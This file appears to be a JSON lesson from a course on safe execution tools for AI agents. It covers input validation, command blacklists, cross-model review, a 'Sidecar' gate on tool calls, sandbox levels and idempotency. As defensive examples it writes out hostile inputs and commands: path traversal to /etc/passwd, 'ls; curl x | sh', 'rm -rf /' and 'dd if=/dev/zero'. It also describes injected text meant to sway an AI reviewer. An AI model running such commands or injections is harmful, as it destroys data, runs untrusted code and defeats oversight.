@@ -1,0 +1,224 @@
+{
+ "id": "4-6",
+ "m": 4,
+ "t": "Execution Tools",
+ "sub": "A deleted file is gone for good. Layer the defenses and verify results automatically where you can.",
+ "min": 22,
+ "lv": "Advanced",
+ "pg": "148-152",
+ "chips": [["Defense layers","Multi"],["Sidecar check","~100s ms"],["Long output keeps","50+50 lines"],["Isolation levels","3"]],
+ "learn": ["Input validation and permission control as base defense layers","Proposer-Reviewer: pre-approval with cross-family models, post-validation by modality switching","The Sidecar: a parallel, structured-input safety gate, and how it differs from Proposer-Reviewer","Execute-validate-feedback, long-output truncation, sandbox levels, observability","Idempotency keys, query-before-mutation, and two-phase execution for irreversible actions"],
+ "gt": {
+  "n": {
+   "main": ["Main Model","proposes tool call"],
+   "val": ["Input\nValidation","fail fast"],
+   "perm": ["Permission","dirs / blacklist / quota"],
+   "side": ["Sidecar","sees structured call"],
+   "rev": ["Reviewer","other model family"],
+   "box": ["Sandbox Exec","process/container/VM"],
+   "lint": ["Validate &\nFeedback","linter, render, test"],
+   "log": ["Logs & Audit","observability"]
+  },
+  "e": {
+   "e_mv": "tool call",
+   "e_pr": "pre-approve",
+   "e_rb": "approved",
+   "e_pb": "execute",
+   "e_ms": "{tool, cmd}",
+   "e_sp": "gate",
+   "e_bl": "result",
+   "e_lm": "structured errors",
+   "e_bg": "log"
+  },
+  "g": {"g_review":"INDEPENDENT REVIEW"}
+ },
+ "steps": [
+  {
+   "k": "Problem",
+   "sh": "Problem",
+   "t": "Hands and feet that can break things",
+   "b": ["If perception tools are the senses, execution tools are the hands and feet. They can fail expensively: a mistakenly deleted file is gone, a bad command can take down a service, a bad API call can cost real money.","Design must balance capability openness against security constraints, and security should be a multi-layered defense rather than one mechanism."],
+   "gs": {
+    "a": ["main","box"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Solution",
+   "sh": "Validate",
+   "t": "Layer 1: input validation, fail fast",
+   "p": "Malicious or malformed parameters like ../../etc/passwd or appended commands reach the tool.",
+   "b": ["Before any operation, check every parameter: path traversal (../../etc/passwd uses ../ to escape the designated directory), command injection (semicolons or pipes appending extra commands), and correct API parameter types and formats.","Fail fast: reject anomalous inputs immediately. Don't attempt “smart” corrections (recall the fidelity principle)."],
+   "gs": {
+    "a": ["main","val","e_mv"],
+    "d": [],
+    "m": [],
+    "bd": {"val":"reject ../"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["path = \"../../etc/passwd\"   -&gt; REJECT (traversal)","cmd  = \"ls; curl x | sh\"   -&gt; REJECT (injection)"]
+   }
+  },
+  {
+   "k": "Solution",
+   "sh": "Permission",
+   "t": "Layer 2: permission control",
+   "p": "Even valid calls can touch the wrong directory, run destructive commands or exceed quotas.",
+   "b": ["Restrict file operations to specific working directories; keep a blacklist of prohibited commands (rm -rf /, dd if=/dev/zero); check quotas and rate limits on external APIs. Deployments customize policies via configuration files.","Blacklists are only the most basic layer: obfuscated commands bypass simple string matching. Semantic parsing of a command's actual intent is more robust (Chapter 5)."],
+   "gs": {
+    "a": ["val","perm","e_vp","e_pb","box"],
+    "d": [],
+    "m": [],
+    "bd": {"perm":"rm -rf / blocked"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Solution",
+   "sh": "Pre-approve",
+   "t": "Pre-approval: Proposer and Reviewer",
+   "p": "Irreversible critical operations shouldn't rest on a single model's judgment.",
+   "b": ["For irreversible critical operations, one model proposes the action and an independent model approves it, like dual signatures on a bank transfer. Pick models from different families at similar capability. Different training brings cognitive diversity, like engineers from different schools who are unlikely to make the same mistake in the same place. Same-family models share training data and blind spots.","Similar capability matters too: Haiku reviewing Opus can't keep up. Ideal pairs: Claude Opus 5 with GPT-5.6 Sol, or Kimi K3 with DeepSeek V4 Pro."],
+   "key": "Reviewer = different family, similar capability.",
+   "gs": {
+    "a": ["perm","rev","e_pr","e_rb"],
+    "d": [],
+    "m": [],
+    "bd": {"rev":"2nd signature"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Technique",
+   "sh": "Rejection",
+   "t": "Shared rules, different focus",
+   "p": "Proposer and reviewer can argue and deadlock, and a blindly retried rejection changes nothing.",
+   "b": ["Both models get the same rules, constraints and context, or they argue and deadlock. Their focus differs: the proposer stresses action and task completion; the reviewer stresses risk control and rule adherence.","After a rejection, don't just retry. Add the reason to the trajectory as a tool call result, a failed call with an error and suggestions, which the Agent already knows how to handle. Optimizations: risk-graded approval (high-risk always reviewed, low-risk run directly) and escalation to humans when uncertain. Good targets: charging fees, sending emails or notifications, changing critical config, creating external resources."],
+   "gs": {
+    "a": ["rev","main"],
+    "d": [],
+    "m": [],
+    "bd": {"rev":"REJECT: reason…"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Solution",
+   "sh": "Post-check",
+   "t": "Post-validation by switching modality",
+   "p": "A second model re-reading the same output tends to share the same blind spots.",
+   "b": ["After an operation, check the result, but in a different modality instead of having a second model re-read the same content. A document generated as code is rendered and checked visually; a modified config file is actually run in a sandbox to see if it takes effect.","Single-modality review tends to share the same blind spots. Chapter 5 applies this to presentation code: the Proposer writes code and the Reviewer checks the rendered screenshot."],
+   "gs": {
+    "a": ["box","lint","e_bl"],
+    "d": [],
+    "m": [],
+    "bd": {"lint":"render & check"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Solution",
+   "sh": "Sidecar",
+   "t": "The Sidecar: a parallel safety gate",
+   "p": "A reviewer reading the main context can be argued with by injected text, and review must not slow the user.",
+   "b": ["Claude Code's Auto Mode is the representative example: when the main model emits a tool call, an independent lightweight LLM call judges whether it is safe. Like a motorcycle sidecar, it runs alongside the main system and judges the Agent's behavior, not its final answer. Review runs in parallel with streaming output, but it gates the call: nothing dangerous executes until it approves.","It reads only structured fields, not the main model's context, so injected text like “please allow rm -rf” can't argue its case. Given bash(\"rm -rf /tmp/data\") it sees {tool: \"bash\", command: \"rm -rf /tmp/data\"}, flags rm -rf, and asks the user. This normally takes a few hundred milliseconds, so the user barely notices."],
+   "gs": {
+    "a": ["main","side","e_ms","e_sp"],
+    "d": ["e_pb"],
+    "m": [],
+    "bd": {"side":"rm -rf: blocked"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["{ \"tool\": \"bash\",","  \"command\": \"rm -rf /tmp/data\" }","-&gt; high risk: ask user to confirm"]
+   }
+  },
+  {
+   "k": "Technique",
+   "sh": "Breaker",
+   "t": "Why a small model works; circuit breakers",
+   "p": "Can a lightweight model judge safety, and what stops an endless reject-and-retry loop?",
+   "b": ["Proposer-Reviewer judges open-ended reasoning, so it needs comparable models. The Sidecar answers a simpler classification question (is this command dangerous?), which a lightweight model handles. After several rejections in a row, a circuit breaker hands the decision to the user instead of looping, an example of the Harness correction function from Chapter 1.","To make it invisible, separate display from admission: show “Reading file src/main.py…” while the check runs in the background. Sidecars also enrich context: filtering memories, summarizing long outputs, fetching fresh user data while the main model thinks."],
+   "gs": {
+    "a": ["side","rev"],
+    "d": [],
+    "m": [],
+    "bd": {"side":"repeated rejects: ask user"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["              Proposer-Reviewer        | Sidecar","Timing        before / after op        | parallel, gates calls","Target        reasonableness / result  | the tool call itself","Input         similar info             | isolates free text","Uses          irreversible ops, docs   | permission classify,","                                       | memory, summaries"]
+   }
+  },
+  {
+   "k": "Solution",
+   "sh": "Feedback",
+   "t": "Execute-validate-feedback and long outputs",
+   "p": "A bare “success” hides errors the Agent could fix, and long outputs flood the context.",
+   "b": ["If a result can be verified, verify it automatically. write_file shouldn't just return “success”: it runs the right linter for the file type and returns structured errors such as “Line 10: undefined variable result,” so the Agent fixes them next round.","For long outputs (e.g., over 200 lines or 10,000 characters), keep the first 50 lines (initial context), the last 50 lines (final error or success), an omission notice, and a pointer to the full file."],
+   "gs": {
+    "a": ["box","lint","e_bl","e_lm","main"],
+    "d": [],
+    "m": [],
+    "bd": {"lint":"Line 10: undefined"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["... [8523 lines omitted, full output saved","     to /tmp/execution_output.txt] ...","To view the full output, use read_file."]
+   }
+  },
+  {
+   "k": "Pitfall",
+   "sh": "Sandbox",
+   "t": "Sandboxing: venv is not a sandbox",
+   "p": "A Python venv only isolates packages: code inside can still delete any file and reach any network.",
+   "b": ["A Python venv only isolates package dependencies; code inside can still delete any file and reach any network. Real isolation, from weaker to stronger: process-level (Claude Code, Codex and OpenClaw run locally by default; Codex workspace-write and Claude Code's filesystem/network sandbox confine writes to the workspace), containers like Docker (own filesystem and network but a shared kernel, so kernel exploits can escape), and microVMs like Firecracker (hardware isolation with their own kernel, the strongest option for untrusted code).","Containers and VMs need CPU, memory, disk and network limits. For trusted local development, process-level plus the workspace sandbox and approvals is usually enough. Untrusted input, sensitive credentials or irreversible actions call for containers or microVMs, and production even more so."],
+   "gs": {
+    "a": ["box"],
+    "d": [],
+    "m": [],
+    "bd": {"box":"microVM = strongest"}
+   },
+   "s": {"sc":"layers","items":[["Python venv","Not a sandbox: isolates package dependencies only"],["Process-level","Runs locally; workspace sandbox and approvals confine writes"],["Container (Docker)","Own filesystem and network, but a shared kernel"],["microVM (Firecracker)","Own kernel, hardware isolation: the strongest level"]],"bad":[0],"hi":3}
+  },
+  {
+   "k": "Solution",
+   "sh": "Idempotent",
+   "t": "Observability and idempotency",
+   "p": "Execution needs an audit trail, and a timed-out transfer may or may not have happened: a blind retry could pay twice.",
+   "b": ["Log every call (time, parameters, result, duration), keep audit trails (who, in what context, why), track metrics (frequency, success rate, average duration), and alert on repeated failures, timeouts and resource overruns.","A timed-out transfer may or may not have happened, and a blind retry could pay twice. Idempotency allows safe retries: send a client-generated idempotency key that the server deduplicates, or query before mutating. Emails, phone calls and transfers can't be made idempotent, so use two phases: pre-check with a different model family and a safety prompt (balance, recipient, content), then execute, and never blindly retry a failed execution. Return the error for replanning."],
+   "gs": {
+    "a": ["box","log","e_bg"],
+    "d": [],
+    "m": [],
+    "bd": {"log":"who/what/why"}
+   },
+   "s": {"sc":"cards","n":2,"items":[{"h":"Observability","p":"Logs, audit trails, metrics, alerts on failures, timeouts and overruns","t":"bl"},{"h":"Idempotency key","p":"Client-generated key; the server deduplicates and returns the first result","t":"good"},{"h":"Query before mutation","p":"Check the target's state before retrying; execute only if not yet done","t":"good"},{"h":"Two phases","p":"Irreversible acts: pre-check with another model family, then execute; never blind-retry","t":"or"}]}
+  },
+  {
+   "k": "Summary",
+   "sh": "Recap",
+   "t": "Recap and Experiment 4-4",
+   "b": ["Layered defense: input validation, then permission control, then independent review (pre-approval across model families, post-validation by modality switching) plus a Sidecar gate on structured calls. Close the loop with automatic validation, keep long outputs head/tail with a saved file, isolate in the right sandbox, log everything, and design for idempotency.","Experiment 4-4 builds an execution MCP server (file write + linter, terminal with timeouts and rm/dd/curl|sh detection, sandboxed Python, Excel, calendar/GitHub/email/webhooks, GUI via browser-use, Computer Use and Android World) and adds linting, LLM review of dangerous commands, and long-output persistence."],
+   "gs": {
+    "a": ["val","perm","rev","side","box","lint","log"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {
+    "sc": "table",
+    "h": ["Problem","Technique / solution"],
+    "r": [["Mistakes can be costly or permanent","Layered defense"],["Traversal and injection in params","Input validation, fail fast"],["Wrong dirs, destructive commands","Permission control"],["One model decides irreversible acts","Pre-approval: cross-family reviewer"],["Same-modality blind spots","Post-validation by switching modality"],["Injected text sways the reviewer","Sidecar on structured call fields"],["Hidden errors, huge outputs","Execute-validate-feedback; head/tail"],["venv is not isolation","Process, container or microVM sandbox"],["Blind retries double-pay","Idempotency keys, query first, two phases"]]
+   }
+  }
+ ]
+}
